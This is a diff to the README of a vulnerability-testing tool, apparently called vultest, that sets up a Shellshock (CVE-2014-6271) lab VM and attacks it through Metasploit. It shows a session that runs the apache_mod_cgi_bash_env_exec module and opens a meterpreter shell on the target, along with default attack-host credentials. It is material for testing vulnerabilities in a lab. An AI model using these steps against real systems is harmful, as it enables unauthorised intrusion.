@@ -375,11 +375,6 @@ vultest >
 ```
 
 ### Remote attack, CVE-2014-6271 as an example
-Before the test, you need to start a host to carry out an attack.
-Currently, only Metasploit is supported as an attack tool.
-We recommend Kali Linux, as a virtual machine if desired.
-
-Let's say IP address of the attack host is 192.168.57.77.
 
 ```
 ❯ ./vultest                                                                                                                                          
@@ -392,14 +387,10 @@ Let's say IP address of the attack host is 192.168.57.77.
     `\/__/     \/_____/    \/___/       \/_/    \/___/     \/_____/      \/_/
 
 
-vultest > set TESTDIR /Users/redsloop/ShellShock-vulenv
-[*] testdir => /Users/redsloop/ShellShock-vulenv
-vultest > set ATTACKHOST 192.168.57.77
-[*] attackhost => 192.168.57.77
-vultest > set ATTACKUSER root
-[*] attackuser => root
-vultest > set ATTACKPASSWD toor
-[*] attackpasswd => toor
+vultest > set TESTDIR $HOME/ShellShockVulenv
+[*] testdir => $HOME/ShellShockVulenv
+vultest > set ATTACKDIR $HOME/AttackEnv
+[*] attackdir => $HOME/AttackEnv
 vultest > test CVE-2014-6271
 Vulnerability environment list
 +--+---------------------------------+
@@ -410,18 +401,25 @@ Vulnerability environment list
 |3 |CVE-2014-6271(yum install httpd) |
 |4 |CVE-2014-6271(yum install latest)|
 +--+---------------------------------+
-Select an id for testing vulnerability envrionment? ShellShock(meterpreter)
-[*] Create vulnerability environment
+Select an id for testing vulnerability envrionment? CVE-2014-6271(yum install httpd)
 Do you select a vagrant image in local? no
 Do you select a vagrant image in Vagrant Cloud? no
-[+] Start up
+[+] Startup
 [+] Reload
 CVE-2014-6271 > exploit
-[+] Metasploit server
+Create an attack machine? Yes
+[*] ATTACKHOST => 192.168.77.77
+[*] ATTACKUSER => vagrant
+[*] ATTACKPASSWD => vagrant
+[*] Prepare for an attack envionment
+[+] Startup
+If you start the attack, puress ENTER key
 [*] Exploit attack
 [+] exploit/multi/http/apache_mod_cgi_bash_env_exec
+Result: Attack Succeed(See Report)
+
 [*] Brake into target machine
-meterpreter > ipconfig
+meterpreter > ifconfig
 
 Interface  1
 ============
@@ -450,12 +448,12 @@ IPv6 Netmask : ffff:ffff:ffff:ffff::
 Interface  3
 ============
 Name         : eth1
-Hardware MAC : 08:00:27:a1:ea:48
+Hardware MAC : 08:00:27:cd:60:8d
 MTU          : 1500
 Flags        : UP,BROADCAST,MULTICAST
 IPv4 Address : 192.168.177.177
 IPv4 Netmask : 255.255.255.0
-IPv6 Address : fe80::a00:27ff:fea1:ea48
+IPv6 Address : fe80::a00:27ff:fecd:608d
 IPv6 Netmask : ffff:ffff:ffff:ffff::
 
 meterpreter > exit
